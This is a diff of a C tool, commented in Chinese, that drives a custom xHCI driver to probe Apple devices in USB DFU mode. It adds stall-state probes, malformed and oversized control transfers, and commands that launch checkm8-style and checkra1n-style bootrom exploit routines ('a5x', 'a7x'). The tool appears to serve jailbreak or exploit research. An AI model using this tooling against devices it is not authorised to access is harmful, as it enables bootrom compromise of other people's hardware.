+    printf("\n[1] 发 stall（02/03 wIndex=0x80）\n");
+    cc = 0;
+    if (getenv("A5SP_ASYNC")) {
+        /* 只推 SETUP、不发状态阶段就掐断 —— 模拟 Arduino 的 ctrlReq(total=0)。
+           设备侧这个请求永远不会"完成"，request 对象可能就挂在那里。 */
+        unsigned long sent = 0;
+        cc = async_ctrl(0x02, 3, 0, 0x80, 0, NULL, 1500, &sent);
+        printf("    stall(异步不发状态) cc=%lu  %s\n", cc,
+               cc == 26 ? "(Stopped，符合预期)" : "(其他)");
+    } else if (getenv("A5SP_INVALID")) {
+        /* 对照：换一个"同样会被 STALL、但语义不同"的请求。
+           如果这一条之后数据阶段还能用，说明问题出在 SET_FEATURE(HALT)
+           这个语义（它真的把 EP0 挂了），而不是"被 STALL 过"这件事本身。 */
+        do_ctrl_out(0x21, 0x99, 0, 0, 0, NULL, &cc);
+        printf("    无效请求 21/99    cc=%lu  %s\n", cc, cc == 6 ? "(STALL，符合预期)" : "(异常)");
+    } else {
+        do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
+        printf("    stall             cc=%lu  %s\n", cc, cc == 6 ? "(STALL，符合预期)" : "(异常)");
+    }
+
+    printf("\n[2] stall 之后逐条试探（每条后复查存活）\n");
+    printf("    %-38s %-6s %s\n", "请求", "结果", "存活");
+
+#define PROBE(label, call) do { \
+        cc = 0xDEAD; \
+        call; \
+        printf("    %-38s cc=%-4lu ", label, cc); \
+        { \
+            unsigned long hc = 0; \
+            do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &hc); \
+            alive = (hc == 6); \
+            printf("%s\n", alive ? "OK" : "断了"); \
+            if (!alive) { printf("    —— 设备不再应答，后面不再测 ——\n"); } \
+        } \
+    } while (0)
+
+    PROBE("02/03 纯 SETUP（复查本身）", do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc));
+
+    if (alive) PROBE("A1/03 GET_STATUS len=6",
+        do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc));
+
+    if (alive) PROBE("21/01 DNLOAD len=0 (ZLP)",
+        do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc));
+
+    if (alive) {
+        memset(buf, 0, sizeof(buf));
+        PROBE("21/01 DNLOAD len=64 数据64",
+            do_ctrl_out_ex(0x21, 1, 0, 0, 64, buf, 64, 300, &cc));
+    }
+
+    if (alive) {
+        memset(buf, 0, sizeof(buf));
+        PROBE("21/01 DNLOAD len=64 数据128（溢出）",
+            do_ctrl_out_ex(0x21, 1, 0, 0, 64, buf, 128, 300, &cc));
+    }
+
+    if (alive) PROBE("80/06 GET_DESC len=0x40",
+        do_ctrl(0x80, 6, 0x0304, 0x040A, 0x40, buf, &cc));
+
+    if (alive) PROBE("00/00 非法标准请求 len=64 数据128",
+        do_ctrl_out_ex(0x00, 0x00, 0, 0, 64, buf, 128, 300, &cc));
+
+    if (alive) PROBE("02/01 CLEAR_FEATURE idx=0x80",
+        do_ctrl_out(0x02, 1, 0, 0x80, 0, NULL, &cc));
+
+    if (alive) PROBE("21/01 DNLOAD len=64 idx=0x80",
+        do_ctrl_out_ex(0x21, 1, 0, 0x80, 64, buf, 64, 300, &cc));
+
+    if (alive) PROBE("A1/03 GET_STATUS（最后复查）",
+        do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc));
+
+#undef PROBE
+
+    printf("\n[3] 收尾：端口复位后能否恢复\n");
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(500);
+    cc = 0;
+    do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
+    printf("    复位后 02/03      cc=%lu  %s\n", cc, cc == 6 ? "(恢复)" : "(仍不通)");
+    ZeroMemory(buf, sizeof(buf));
+    do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);
+    printf("    复位后 GET_STATUS cc=%lu  state=%d\n", cc, (int)buf[4]);
+
+    return 0;
 }
 
 int main(int argc, char **argv)
@@ -1278,6 +2856,61 @@ int main(int argc, char **argv)
         if (d7[0] == 1) printf("  => controller knows the endpoint\n");
         else if (d7[0] == 19) printf("  => Context State Error: endpoint state wrong\n");
         return 0;
+    }
+
+    if (argc > 1 && strcmp(argv[1], "dfuleak") == 0) {
+        unsigned long p = (argc > 2) ? strtoul(argv[2], NULL, 10) : 1;
+        return cmd_dfuleak(p);
+    }
+
+    if (argc > 2 && strcmp(argv[1], "replay") == 0) {
+        unsigned long p = (argc > 3) ? strtoul(argv[3], NULL, 10) : 1;
+        return cmd_replay(p, argv[2]);
+    }
+
+    if (argc > 1 && strcmp(argv[1], "dfutm") == 0) {
+        unsigned long p = (argc > 2) ? strtoul(argv[2], NULL, 10) : 1;
+        return cmd_dfutm(p);
+    }
+
+    if (argc > 1 && strcmp(argv[1], "dfubatch") == 0) {
+        unsigned long p = (argc > 2) ? strtoul(argv[2], NULL, 10) : 1;
+        return cmd_dfubatch(p);
+    }
+
+    if (argc > 2 && strcmp(argv[1], "dfuimg") == 0) {
+        unsigned long p = (argc > 3) ? strtoul(argv[3], NULL, 10) : 1;
+        return cmd_dfuimg(p, argv[2]);
+    }
+
+    if (argc > 1 && strcmp(argv[1], "dfuserial") == 0) {
+        unsigned long p = (argc > 2) ? strtoul(argv[2], NULL, 10) : 1;
+        return cmd_dfuserial(p);
+    }
+
+    if (argc > 1 && strcmp(argv[1], "dfutest6") == 0) {
+        unsigned long p = (argc > 2) ? strtoul(argv[2], NULL, 10) : 1;
+        return cmd_dfutest6(p);
+    }
+
+    if (argc > 1 && strcmp(argv[1], "dfutest5") == 0) {
+        unsigned long p = (argc > 2) ? strtoul(argv[2], NULL, 10) : 1;
+        return cmd_dfutest5(p);
+    }
+
+    if (argc > 1 && strcmp(argv[1], "dfutest4") == 0) {
+        unsigned long p = (argc > 2) ? strtoul(argv[2], NULL, 10) : 1;
+        return cmd_dfutest4(p);
+    }
+
+    if (argc > 1 && strcmp(argv[1], "dfutest2") == 0) {
+        unsigned long p = (argc > 2) ? strtoul(argv[2], NULL, 10) : 1;
+        return cmd_dfutest2(p);
+    }
+
+    if (argc > 1 && strcmp(argv[1], "dfutest") == 0) {
+        unsigned long p = (argc > 2) ? strtoul(argv[2], NULL, 10) : 1;
+        return cmd_dfutest(p);
     }
 
     if (argc > 1 && strcmp(argv[1], "caps") == 0) {
@@ -1857,6 +3490,55 @@ int main(int argc, char **argv)
          2. 每个阶段之间做端口复位（参考实现的 loop 每阶段都 setUsbTaskState(RESET_DEVICE)）
          3. overwrite 用 00/00 这个"非法标准请求"（不走合法 DNLOAD）
        用法：xtest a5ref <port> [spN] [full] [nors] [stall] [owdn] [8940|8942|8945] */
+    /* stats：读驱动里的 EP0 复位计数器。
+       restart_ok 应随传输次数增长；restart_fail 一旦上涨，说明环没复位，
+       后面所有传输都会超时（这才是 a5x 卡死的真因）。 */
+    if (argc > 1 && strcmp(argv[1], "stats") == 0) {
+        unsigned long st[3] = {0, 0, 0}, got = 0;
+        if (ioctl(IMAG_XHCI_STATS, NULL, 0, st, sizeof(st), &got)) {
+            printf("读计数器失败（err=%lu）\n", GetLastError());
+            return 1;
+        }
+        printf("EP0 复位成功 %lu 次\n", st[0]);
+        printf("EP0 复位失败 %lu 次\n", st[1]);
+        printf("Stop EP 异常  %lu 次\n", st[2]);
+        return 0;
+    }
+
+    /* release：把 xHCI 控制器交还系统 usbxhci（不重启、不拔线）
+       之后 irecovery / libusb 这类外部工具才能访问设备。
+       注意：交还后本工具也不能再访问，需重新安装 imagxhci。 */
+    if (argc > 1 && strcmp(argv[1], "release") == 0) {
+        char exe[MAX_PATH], cmd[MAX_PATH + 160];
+        char *slash;
+        GetModuleFileNameA(NULL, exe, MAX_PATH);
+        slash = strrchr(exe, '\\');
+        if (slash) *slash = 0;
+        _snprintf(cmd, sizeof(cmd),
+                  "powershell -NoProfile -ExecutionPolicy Bypass -File \"%s\\release-driver.ps1\"",
+                  exe);
+        printf("%s\n", cmd);
+        return system(cmd);
+    }
+
+    /* flags <0|1>：1 = 传输结束后不 Reset EP（保留主机侧数据 toggle，Arduino 语义） */
+    if (argc > 1 && strcmp(argv[1], "flags") == 0) {
+        unsigned long f = (argc > 2) ? strtoul(argv[2], NULL, 0) : 1;
+        int rc = ioctl(IMAG_XHCI_SETFLAGS, &f, sizeof(f), NULL, 0, NULL);
+        printf("SkipResetEp=%lu -> %s\n", f, rc == 0 ? "已设置" : "失败");
+        return rc == 0 ? 0 : 1;
+    }
+
+    /* a5sp <port>：stall 之后的状态探测 */
+    if (argc > 2 && strcmp(argv[1], "a5sp") == 0) {
+        return a5probe_run(strtoul(argv[2], NULL, 0));
+    }
+
+    /* a5x <port>：checkm8-a5 一比一复刻 */
+    if (argc > 2 && strcmp(argv[1], "a5x") == 0) {
+        return a5x_pwn(strtoul(argv[2], NULL, 0));
+    }
+
     /* a7r <port> [次数]：连续撞时序窗口，出 PWND 就停 */
     if (argc > 2 && strcmp(argv[1], "a7r") == 0) {
         unsigned long port = strtoul(argv[2], NULL, 0);
@@ -1878,7 +3560,9 @@ int main(int argc, char **argv)
 
     /* a7x <port>：checkra1n 完整两阶段流程 */
     if (argc > 2 && strcmp(argv[1], "a7x") == 0) {
-        return a7x_pwn(strtoul(argv[2], NULL, 0));
+        return a7x_pwn2(strtoul(argv[2], NULL, 0),
+                        (argc > 3) ? atoi(argv[3]) : 100,
+                        (argc > 4) ? atoi(argv[4]) : 7936);
     }
 
     /* a7c <port> [leak] [truncUs]：checkra1n 路线的 A7 */
@@ -1901,7 +3585,7 @@ int main(int argc, char **argv)
         unsigned char pb[8];
         char ser[256];
 
-        ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+        tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
         Sleep(300);
         read_serial(ser, sizeof(ser));
         printf("dev: %s\n", ser);
@@ -2066,7 +3750,7 @@ int main(int argc, char **argv)
         printf("  status-in        cc=%lu\n", cc);
 
         cc = 0;
-        do_ctrl(0x21, 1, 0, 0, 0, NULL, &cc);
+        do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc);
         printf("  zlp              cc=%lu\n", cc);
 
         ZeroMemory(st, sizeof(st));
